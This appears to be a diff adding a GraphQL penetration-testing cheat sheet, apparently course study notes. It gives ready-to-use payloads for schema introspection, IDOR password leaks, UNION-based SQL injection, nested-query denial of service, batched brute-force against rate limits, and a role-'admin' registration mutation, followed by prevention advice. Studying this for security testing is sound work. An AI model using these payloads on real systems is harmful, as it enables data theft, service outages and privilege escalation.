@@ -1,0 +1,141 @@
+==================================================================
+GRAPHQL ATTACKS -- CHEAT SHEET
+Introspection | IDOR | Injection | DoS & Batching | Mutations
+==================================================================
+
+# --- Where to look ---
+# Single endpoint handling all queries: /graphql, /api/graphql, /v1/graphql, /gql
+# Look for a GraphiQL / Apollo / GraphQL Playground IDE exposed directly
+
+# --- Fingerprint the engine ---
+git clone https://github.com/dolevf/graphw00f
+python3 main.py -d -f -t http://TARGET
+# Sends malformed/edge-case queries to identify engine (Graphene, Apollo, etc.)
+# -> check github.com/nicholasaleks/graphql-threat-matrix for known weaknesses
+
+##################################################################
+# 1. INTRODUCTION
+##################################################################
+# GraphQL is a query language for APIs served over ONE endpoint that handles
+# every read (query), write (mutation), and relation (nested field) that
+# REST would normally spread across many endpoints.
+
+{ users { id username role } }                        # basic query
+{ posts { title author { username role } } }           # follow a relation
+
+##################################################################
+# 2. INFORMATION DISCLOSURE & INTROSPECTION (dump the whole schema)
+##################################################################
+{ __schema { types { name } } }                       # list all types
+{ __type(name: "UserObject") { name fields { name type { name kind } } } }   # fields of a type
+{ __schema { queryType { fields { name } } } }        # list all queries
+{ __schema { mutationType { name fields { name args { name type { name } } } } } }  # list all mutations
+
+# Full canonical introspection query (dumps everything: queries, mutations, types, args):
+# -> see getintrospectionquery.com or any "full introspection query" reference
+# Paste result into GraphQL-Voyager (https://graphql-kit.com/graphql-voyager/) to visualize schema/relations
+
+##################################################################
+# 3. IDOR (broken authorization)
+##################################################################
+{ user(username: "test") { id username msg role } }   # swap username -> access other users' data
+{ user(username: "test") { username password } }      # add sensitive field found via introspection -> leak password
+
+##################################################################
+# 4. INJECTION ATTACKS
+##################################################################
+
+# --- SQL Injection ---
+# 1. Find which queries take args, and which arg (error message leaks it):
+{ postByAuthor(author: "") { id title } }
+# -> "argument 'author' of type String is required but not provided"
+# 2. Test with comment payload (admin --) and single quote (') to confirm (null result vs SQL error)
+{ user(username: "htb-stdnt'") { uuid username role } }   # SQL syntax error confirms injection
+# 3. UNION-based exfil (match column count to the object's field count, use GROUP_CONCAT for multi-row):
+{ user(username: "x' UNION SELECT 1,2,GROUP_CONCAT(table_name),4,5,6 FROM information_schema.tables WHERE table_schema=database()-- -") { username } }
+
+# --- XSS ---
+# Check if injected payloads are reflected unsanitized in GraphQL error messages
+# (e.g. send a string where an Int is expected: post(id: "<script>alert(1)</script>"))
+
+##################################################################
+# 5. DENIAL-OF-SERVICE & BATCHING
+##################################################################
+
+# --- Nested/circular query DoS ---
+# Abuse a type-relationship loop (e.g. post -> author -> posts -> author ...), nest it many
+# levels deep to make the response grow exponentially and crash/slow the backend:
+{ posts { author { posts { edges { node { author { username } } } } } } }
+# repeat the nesting N times deeper for a bigger impact
+
+# --- Batching (rate-limit bypass) ---
+# Send a JSON array of queries in a single HTTP request -- backend may execute all of them:
+[
+    {"query":"{user(username: \"admin\") {uuid}}"},
+    {"query":"{post(id: 1) {title}}"}
+]
+# Abuse case: put thousands of login mutations in ONE request to multiply effective
+# brute-force rate past a per-request rate limit
+
+##################################################################
+# 6. MUTATIONS -> PRIVILEGE ESCALATION
+##################################################################
+# 1. Enumerate mutation name + required input type via introspection (mutationType)
+# 2. Enumerate the input object's fields:
+{ __type(name: "RegisterUserInput") { name inputFields { name description defaultValue } } }
+# 3. If a mutation accepts attacker-controlled fields like "role", abuse it:
+mutation {
+  registerUser(input: {username: "pwn", password: "5f4dcc3b5aa765d61d8327deb882cf99", role: "admin", msg: "Hacked!"}) {
+    user { username password msg role }
+  }
+}
+# (password here is MD5 of "password" -- echo -n 'password' | md5sum)
+
+##################################################################
+# 7. TOOLS OF THE TRADE
+##################################################################
+python3 graphql-cop.py -t http://TARGET/graphql
+# Automated checks: introspection enabled, batching allowed, alias/field/directive
+# overloading, GET-based queries (CSRF), exposed GraphiQL IDE, etc.
+
+# InQL (Burp extension, via BApp Store)
+# Adds GraphQL-aware tabs in Proxy/Repeater + right-click "Generate queries with InQL Scanner"
+# to auto-generate all discoverable queries/mutations from introspection
+
+##################################################################
+# 8. PREVENTION
+##################################################################
+# Disable introspection in production; return generic (non-verbose) error messages
+# Sanitize/validate all arguments (allowlist, not denylist) -- treat GraphQL args like any input
+# Enforce query depth limits and max query cost/size to stop nested-loop DoS
+# Disable batching, or strictly limit query depth/size when batching is required
+# Rate-limit the endpoint itself (not just per logical request) to blunt batching abuse
+# Require authentication before the GraphQL endpoint is reachable where possible
+# Enforce authorization checks on every query AND every mutation (not just on the frontend)
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+App exposes a single endpoint like /graphql handling all queries
+  -> Fingerprint with graphw00f, then try a full introspection query
+
+Introspection is enabled
+  -> Dump schema -> visualize in GraphQL-Voyager -> map queries/mutations/types
+
+A query returns another user's data just by changing an argument
+  -> IDOR: re-query with a different username/id, add sensitive fields (e.g. password)
+
+A query argument throws a raw SQL error (or behaves oddly on ' / --)
+  -> SQLi: match column count to the object's fields, use UNION + GROUP_CONCAT
+
+Schema has a circular type relationship (e.g. author <-> posts)
+  -> DoS: nest the query many levels deep to blow up response size
+
+Login/sensitive action is done via a GraphQL query/mutation
+  -> Test batching: array of queries in one HTTP request to bypass rate limits
+
+A mutation accepts fields like "role" or other privileged attributes
+  -> Privilege escalation: register/update with role: "admin"
+
+==================================================================
